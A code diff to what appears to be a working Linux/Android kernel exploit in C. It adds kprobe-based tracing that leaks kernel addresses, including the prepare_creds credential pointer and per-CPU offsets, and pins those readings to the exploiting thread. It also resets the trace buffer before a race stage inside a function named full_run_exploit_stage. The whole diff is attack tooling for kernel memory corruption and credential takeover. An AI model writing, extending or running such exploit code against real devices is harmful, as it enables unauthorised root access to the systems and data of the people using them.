@@ -2011,20 +2011,93 @@ static bool p2_trace_line_owned(const char *line)
 	return p2_trace_tid_owner(strtol(dash + 1, NULL, 10));
 }
 
+static int p2_trace_write(const char *path, const char *s)
+{
+	int fd = open(path, O_WRONLY | O_CLOEXEC);
+	ssize_t n;
+
+	if (fd < 0)
+		return -errno;
+	n = write(fd, s, strlen(s));
+	if (n != (ssize_t)strlen(s)) {
+		int e = errno;
+		close(fd);
+		return e ? -e : -EIO;
+	}
+	close(fd);
+	return 0;
+}
+
+static int p2_trace_append(const char *path, const char *s)
+{
+	int fd = open(path, O_WRONLY | O_APPEND | O_CLOEXEC);
+	ssize_t n;
+
+	if (fd < 0)
+		return -errno;
+	n = write(fd, s, strlen(s));
+	if (n != (ssize_t)strlen(s)) {
+		int e = errno;
+		close(fd);
+		return e ? -e : -EIO;
+	}
+	close(fd);
+	return 0;
+}
+
 static void p2_trace_quiesce(void)
 {
-	int fd;
+	(void)p2_trace_write("/sys/kernel/tracing/events/irq/enable", "0");
+	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "0");
+}
 
-	fd = open("/sys/kernel/tracing/events/irq/enable", O_WRONLY);
-	if (fd >= 0) {
-		if (write(fd, "0", 1) < 0) { /* ignore */ }
-		close(fd);
+static void p2_trace_clear_and_rearm(void)
+{
+	(void)p2_trace_write("/sys/kernel/tracing/trace", "\n");
+	(void)p2_trace_write("/sys/kernel/tracing/events/irq/enable", "1");
+	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "1");
+}
+
+/* Own the three probes required by this C chain. Other miuibpf probes are not touched. */
+static int p2_trace_setup(void)
+{
+	static const char *const remove_defs[] = {
+		"-:irq/sbr\n", "-:irq/pcr\n", "-:irq/pco\n"
+	};
+	static const char *const add_defs[] = {
+		"p:irq/sbr skb_rbtree_purge root=$arg1:u64 node=+0($arg1):u64 nusers=+0xec(+0($arg1)):u32 ndestr=+0x60(+0($arg1)):u64 nfclone=+0x7e(+0($arg1)):u8\n",
+		"r:irq/pcr prepare_creds ret=$retval:u64\n",
+		"p:irq/pco __arm64_sys_getuid o0=@__per_cpu_offset:u64 o1=@__per_cpu_offset+8:u64 o2=@__per_cpu_offset+16:u64 o3=@__per_cpu_offset+24:u64 o4=@__per_cpu_offset+32:u64 o5=@__per_cpu_offset+40:u64 o6=@__per_cpu_offset+48:u64 o7=@__per_cpu_offset+56:u64 o8=@__per_cpu_offset+64:u64 o9=@__per_cpu_offset+72:u64\n"
+	};
+	const char *kp = "/sys/kernel/tracing/kprobe_events";
+	unsigned int i;
+	int rc = 0;
+
+	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "0");
+	(void)p2_trace_write("/sys/kernel/tracing/events/irq/enable", "0");
+	for (i = 0; i < sizeof(remove_defs) / sizeof(remove_defs[0]); i++)
+		(void)p2_trace_append(kp, remove_defs[i]);
+	for (i = 0; i < sizeof(add_defs) / sizeof(add_defs[0]); i++) {
+		rc = p2_trace_append(kp, add_defs[i]);
+		if (rc != 0) {
+			fprintf(stderr, "O3X_TRACE add[%u] rc=%d errno=%d\n", i, rc, errno);
+			return rc;
+		}
 	}
-	fd = open("/sys/kernel/tracing/tracing_on", O_WRONLY);
-	if (fd >= 0) {
-		if (write(fd, "0", 1) < 0) { /* ignore */ }
-		close(fd);
+	if ((rc = p2_trace_write("/sys/kernel/tracing/buffer_size_kb", "1024")) != 0 ||
+	    (rc = p2_trace_write("/sys/kernel/tracing/events/irq/enable", "1")) != 0 ||
+	    (rc = p2_trace_write("/sys/kernel/tracing/tracing_on", "1")) != 0) {
+		fprintf(stderr, "O3X_TRACE enable rc=%d errno=%d\n", rc, errno);
+		return rc;
 	}
+	if ((rc = p2_trace_write("/sys/kernel/tracing/trace", "\n")) != 0) {
+		fprintf(stderr, "O3X_TRACE clear rc=%d errno=%d\n", rc, errno);
+		return rc;
+	}
+	(void)syscall(SYS_getuid);
+	printf("O3X_TRACE sbr=1 pcr=1 pco=1 buffer_kb=1024 rc=0\n");
+	fflush(stdout);
+	return 0;
 }
 
 static uint64_t p2_trace_last_u64(const char *event_tag, const char *field_name)
@@ -2038,6 +2111,8 @@ static uint64_t p2_trace_last_u64(const char *event_tag, const char *field_name)
 	if (f == NULL)
 		return 0;
 	while (fgets(line, sizeof(line), f) != NULL) {
+		if (!p2_trace_line_owned(line))
+			continue;
 		p = strstr(line, event_tag);
 		if (p == NULL)
 			continue;
@@ -2058,6 +2133,8 @@ static uint64_t p2_trace_pco_value(int cpu)
 {
 	char field[32];
 
+	/* Make this task issue getuid so pco records all offsets under our own TID. */
+	(void)syscall(SYS_getuid);
 	snprintf(field, sizeof(field), "o%d=", cpu);
 	return p2_trace_last_u64(": pco:", field);
 }
@@ -2073,8 +2150,10 @@ static int p2_own_cred_setup(void)
 		return -1;
 	if (child > 0)
 		_exit(0);
+	/* The fork path emits pcr under the pre-fork TID; read it first, then own our TID. */
 	g_srf_cred = p2_trace_last_u64(": pcr:", "ret=");
-	fprintf(stderr, "CREDPTR %llx\n", (unsigned long long)g_srf_cred);
+	p2_trace_caller_tid = syscall(SYS_gettid);
+	fprintf(stderr, "CREDPTR %llx tid=%ld\n", (unsigned long long)g_srf_cred, p2_trace_caller_tid);
 	return g_srf_cred == 0 ? -1 : 0;
 }
 
@@ -2862,6 +2941,8 @@ static bool full_run_exploit_stage(struct full_exploit_stage *stage,
 		return false;
 	}
 
+	/* Only our low-volume probes are registered. Reset the ring before each hazardous gate. */
+	p2_trace_clear_and_rearm();
 	error_number = distinct_run_dual_race(&config, filter, old_cpu,
 					      morph_cpu, v_cpu, q_cpu,
 					      &stage->race);
@@ -2881,6 +2962,7 @@ static bool full_run_exploit_stage(struct full_exploit_stage *stage,
 	fprintf(stderr, "SRF node=%llx pcoff=%llx cred=%llx\n",
 		(unsigned long long)g_srf_node, (unsigned long long)g_srf_pcoff,
 		(unsigned long long)g_srf_cred);
+	p2_trace_quiesce();
 	if (g_srf_node == 0 || g_srf_pcoff == 0 || g_srf_cred == 0)
 		distinct_fail("srf trace value missing");
 	full_uhid_preopen(FULL_MESSAGES_PER_CPU * 4U * FULL_RECLAIM_CPU_COUNT);
@@ -3402,6 +3484,10 @@ int main(int argc, char **argv)
 	cpu_ring[2] = v_cpu;
 	cpu_ring[3] = q_cpu;
 
+	if (p2_trace_setup() != 0) {
+		fprintf(stderr, "own trace setup failed\n");
+		return 1;
+	}
 	if (p2_own_cred_setup() != 0) {
 		fprintf(stderr, "own cred setup failed\n");
 		return 1;
